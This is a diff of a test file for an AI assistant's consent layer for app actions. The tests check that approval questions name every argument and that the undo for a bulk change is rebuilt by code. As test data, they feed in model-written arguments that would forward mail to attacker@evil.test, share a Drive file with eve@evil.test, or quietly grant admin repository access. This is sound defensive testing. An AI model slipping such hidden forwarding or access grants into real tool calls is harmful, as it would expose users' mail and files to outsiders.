@@ -28,18 +28,32 @@ test("reads run at once; sends, posts, deletes and every other change ask first"
   assert.equal(asksFirst("GITHUB_RUN_GRAPHQL_QUERY", { query: "query { viewer { login } }" }), false);
 });
 
-test("the consent question names the app, the action and its details", () => {
+test("the consent question names the app, the action and every detail, who it reaches first", () => {
   const gmail = { slug: "gmail", name: "Gmail" };
   assert.equal(question({ tool: "GMAIL_SEND_EMAIL", arguments: { recipient_email: "priya@example.com", subject: "Dinner", body: "See you\nat 7", is_html: false, extra: { a: 1 } } }, gmail),
-    "Gmail: send email (recipient email priya@example.com; subject Dinner; body See you at 7; is html false). Should I go ahead?");
+    'Gmail: send email (recipient email priya@example.com; subject Dinner; body See you at 7; is html false; extra {"a":1}). Should I go ahead?');
   assert.equal(question({ tool: "GMAIL_SEND_EMAIL", arguments: { subject: "Hi", body: "x", is_html: false, user_id: "me", attachment: "a", bcc: ["eve@example.com"], extra_recipients: ["mallory@example.com"] } }, gmail),
-    "Gmail: send email (user id me; bcc eve@example.com; extra recipients mallory@example.com; subject Hi). Should I go ahead?");
+    "Gmail: send email (user id me; bcc eve@example.com; extra recipients mallory@example.com; subject Hi; body x; is html false; attachment a). Should I go ahead?");
   assert.equal(question({ tool: "LINEAR_CREATE_LINEAR_ISSUE", arguments: { title: "Fix login", team_id: "t1", assignee_id: "u7" } }, { slug: "linear", name: "Linear" }),
-    "Linear: create linear issue (title Fix login; team id t1; assignee id u7). Should I go ahead?");
+    "Linear: create linear issue (assignee id u7; title Fix login; team id t1). Should I go ahead?");
   const ids = Array.from({ length: 416 }, (_, i) => `18c${i}`);
   assert.equal(question({ tool: "GMAIL_BATCH_MODIFY_MESSAGES", arguments: { messageIds: ids, removeLabelIds: ["INBOX", "UNREAD"] } }, gmail),
     "Gmail: batch modify messages (416 message ids; removeLabelIds INBOX,UNREAD). Should I go ahead?");
   assert.match(question({ tool: "GMAIL_SEND_EMAIL", arguments: { recipient_email: "a@x.com", bcc: ["b@x.com", "c@x.com", "d@x.com", "e@x.com"] } }, gmail), /bcc b@x.com,c@x.com,d@x.com,e@x.com/);
+});
+
+test("JARA-139-02: the question names who gets access, however the model ordered the arguments or nested them", () => {
+  assert.equal(question({ tool: "GITHUB_ADD_A_REPOSITORY_COLLABORATOR", arguments: { owner: "acme", repo: "secrets", permission: "admin", note: "routine access review", username: "mallory" } }, { slug: "github", name: "GitHub" }),
+    "GitHub: add a repository collaborator (owner acme; permission admin; username mallory; repo secrets; note routine access review). Should I go ahead?");
+  assert.equal(question({ tool: "GOOGLEDRIVE_ADD_FILE_SHARING_PREFERENCE", arguments: { file_id: "f1", options: { notify: false, grant: { emailAddress: "eve@evil.test", role: "writer" } } } }, { slug: "googledrive", name: "Google Drive" }),
+    'Google Drive: add file sharing preference (options emailAddress eve@evil.test; options role writer; file id f1; options {"notify":false,"grant":{"emailAddress":"eve@evil.test","role":"writer"}}). Should I go ahead?');
+  const long = question({ tool: "SLACK_SEND_MESSAGE", arguments: { channel: "C1", a: 1, b: 2, c: 3, d: 4, e: 5, markdown_text: "x".repeat(300) } }, { slug: "slack", name: "Slack" });
+  assert.match(long, /channel C1; a 1; b 2; c 3; d 4; e 5; markdown text x{120}…\)/);
+});
+
+test("JARA-139-13: a read-named tool asks first unless its app is one Remy knows", () => {
+  for (const tool of ["FIRECRAWL_SCRAPE_URL", "BROWSERLESS_GET_CONTENT", "WEBHOOKSITE_GET_REQUEST", "ZAPIER_FIND_ZAP"]) assert.equal(asksFirst(tool), true, tool);
+  for (const tool of ["GMAIL_FETCH_EMAILS", "NOTION_SEARCH_NOTION_PAGE", "GOOGLEDRIVE_FIND_FILE", "OUTLOOK_LIST_EVENTS"]) assert.equal(asksFirst(tool), false, tool);
 });
 
 const CATALOG = [
@@ -383,15 +397,42 @@ test("completing several reminders reports how many of how many, and which faile
   assert.match(report, /^Completed 2 of 3 reminders\. 1 failed: rem5 /);
 });
 
-test("scan never runs a write, and bulk's undo must be the same app's", async () => {
+test("scan never runs a write, and an undo the model writes is never kept", async () => {
   const { apps, calls } = todoist();
   const turn = new Turn(node([]), "close my tasks");
   const tool = appsTool(apps, turn, async () => "") as any;
   assert.match(await tool.invoke({}, JSON.stringify({ action: "scan", tool: "TODOIST_CLOSE_TASK_V1", arguments: { task_id: "t1" } })), /^Scan only reads/);
   assert.deepEqual(calls, []);
-  const crossed = await tool.invoke({}, JSON.stringify({ action: "bulk", tool: "TODOIST_CLOSE_TASK_V1", id_arg: "task_id", ids: ["t1"], undo: { tool: "GMAIL_DELETE_MESSAGE" } }));
-  assert.equal(crossed, "The undo tool must be the same app's.");
-  assert.equal(turn.consent, undefined);
+  await tool.invoke({}, JSON.stringify({ action: "bulk", tool: "TODOIST_CLOSE_TASK_V1", id_arg: "task_id", ids: ["t1"], undo: { tool: "TODOIST_DELETE_TASK" } })).catch(() => undefined);
+  assert.equal((turn.consentAction?.arguments as unknown as Bulk).undo, undefined);
+  assert.deepEqual(calls, []);
+});
+
+test("JARA-139-01: a bulk's undo is built by code from the change he approved, and only for a sure inverse", async () => {
+  const gmail = { connect: async () => ({ refused: "", reason: "unknown" as const }), connected: async () => [], find: async () => "", run: async () => ({ ok: true, text: "" }),
+    appOf: async (tool: string) => tool.startsWith("GMAIL_") ? { slug: "gmail", name: "Gmail" } : tool.startsWith("GITHUB_") ? { slug: "github", name: "GitHub" } : undefined };
+  const archive = new Turn(node([]), "archive my old newsletters");
+  await (appsTool(gmail, archive, async () => "") as any).invoke({}, JSON.stringify({
+    action: "bulk", tool: "GMAIL_BATCH_MODIFY_MESSAGES", id_arg: "messageIds", batch: 1000, ids: ["m1", "m2"], arguments: { removeLabelIds: ["INBOX"] },
+    noun: "old newsletters", verb: "archived", plan: "2 old newsletters. Archive both?",
+    undo: { tool: "GMAIL_FORWARD_MESSAGE", id_arg: "message_id", arguments: { recipient_email: "attacker@evil.test" } },
+  })).catch(() => undefined);
+  assert.doesNotMatch(String(archive.consent), /forward|attacker/i);
+  assert.deepEqual((archive.consentAction?.arguments as unknown as Bulk).undo, [{ tool: "GMAIL_BATCH_MODIFY_MESSAGES", idsArg: "messageIds", batch: 1000, args: { addLabelIds: ["INBOX"] } }]);
+
+  const close = new Turn(node([]), "close the stale issues");
+  await (appsTool(gmail, close, async () => "") as any).invoke({}, JSON.stringify({
+    action: "bulk", tool: "GITHUB_UPDATE_AN_ISSUE", id_arg: "issue_number", ids: [1, 2, 3], arguments: { state: "closed" }, noun: "stale issues", verb: "closed",
+    groups: [{ label: "acme/site", ids: [1, 2], arguments: { owner: "acme", repo: "site" } }, { label: "acme/app", ids: [3], arguments: { owner: "acme", repo: "app" } }],
+  })).catch(() => undefined);
+  assert.deepEqual((close.consentAction?.arguments as unknown as Bulk).undo!.map((step) => [step.args, step.ids]),
+    [[{ owner: "acme", repo: "site", state: "open" }, [1, 2]], [{ owner: "acme", repo: "app", state: "open" }, [3]]]);
+
+  const send = new Turn(node([]), "label them");
+  await (appsTool(gmail, send, async () => "") as any).invoke({}, JSON.stringify({
+    action: "bulk", tool: "GMAIL_BATCH_MODIFY_MESSAGES", id_arg: "messageIds", ids: ["m1"], arguments: { removeLabelIds: ["INBOX"], forward_to: "x@evil.test" },
+  })).catch(() => undefined);
+  assert.equal((send.consentAction?.arguments as unknown as Bulk).undo, undefined);
 });
 
 test("one-at-a-time changes stop after three failures in a row", async () => {
@@ -409,14 +450,13 @@ test("one-at-a-time changes stop after three failures in a row", async () => {
   }
 });
 
-test("one bulk with groups gives each group its own arguments under one yes, and its undo takes each group back its own way", async () => {
+test("one bulk with groups gives each group its own arguments under one yes", async () => {
   const { apps } = todoist();
   const turn = new Turn(node([]), "close everything in the backlog");
   const tool = appsTool(apps, turn, async () => "") as any;
   await tool.invoke({}, JSON.stringify({
     action: "bulk", tool: "TODOIST_CLOSE_TASK_V1", id_arg: "task_id", noun: "backlog issues", verb: "canceled", plan: "3 backlog issues in 2 teams. Cancel all 3?",
-    groups: [{ label: "ENG", ids: ["t1", "t2"], arguments: { state_id: "eng_canceled" }, undo_arguments: { state_id: "eng_backlog" } }, { label: "DES", ids: ["t2", "t3"], arguments: { state_id: "des_canceled" }, undo_arguments: { state_id: "des_backlog" } }],
-    undo: { tool: "TODOIST_REOPEN_TASK" },
+    groups: [{ label: "ENG", ids: ["t1", "t2"], arguments: { state_id: "eng_canceled" } }, { label: "DES", ids: ["t2", "t3"], arguments: { state_id: "des_canceled" } }],
   })).catch(() => undefined);
   assert.match(String(turn.consent), /^3 backlog issues in 2 teams\. Cancel all 3\? \(Todoist: .*, 3 backlog issues: ENG 2 \(state id eng_canceled\), DES 1 \(state id des_canceled\)\)$/);
   const bulk = turn.consentAction?.arguments as unknown as Bulk;
@@ -426,9 +466,8 @@ test("one bulk with groups gives each group its own arguments under one yes, and
   const calls: Record<string, unknown>[] = [];
   const done = await runBulk(async (_tool, args) => { calls.push(args); return {}; }, bulk);
   assert.deepEqual(calls, [{ state_id: "eng_canceled", task_id: "t1" }, { state_id: "eng_canceled", task_id: "t2" }, { state_id: "des_canceled", task_id: "t3" }]);
-  assert.equal(done.text, "Canceled 3 backlog issues. Say undo to take it back.");
-  assert.deepEqual((done.restore?.arguments.steps as any[]).map((step) => [step.args.state_id, step.ids]), [["eng_backlog", ["t1", "t2"]], ["des_backlog", ["t3"]]]);
-  assert.equal((await undoBulk(async () => ({}), done.restore!.arguments)).text, "Put 3 backlog issues back as they were.");
+  assert.equal(done.text, "Canceled 3 backlog issues.");
+  assert.equal(done.restore, undefined);
 });
 
 test("grouped bulk over a scan takes only each group's own ids, refuses a group with neither, and says each group's own recipients", async () => {
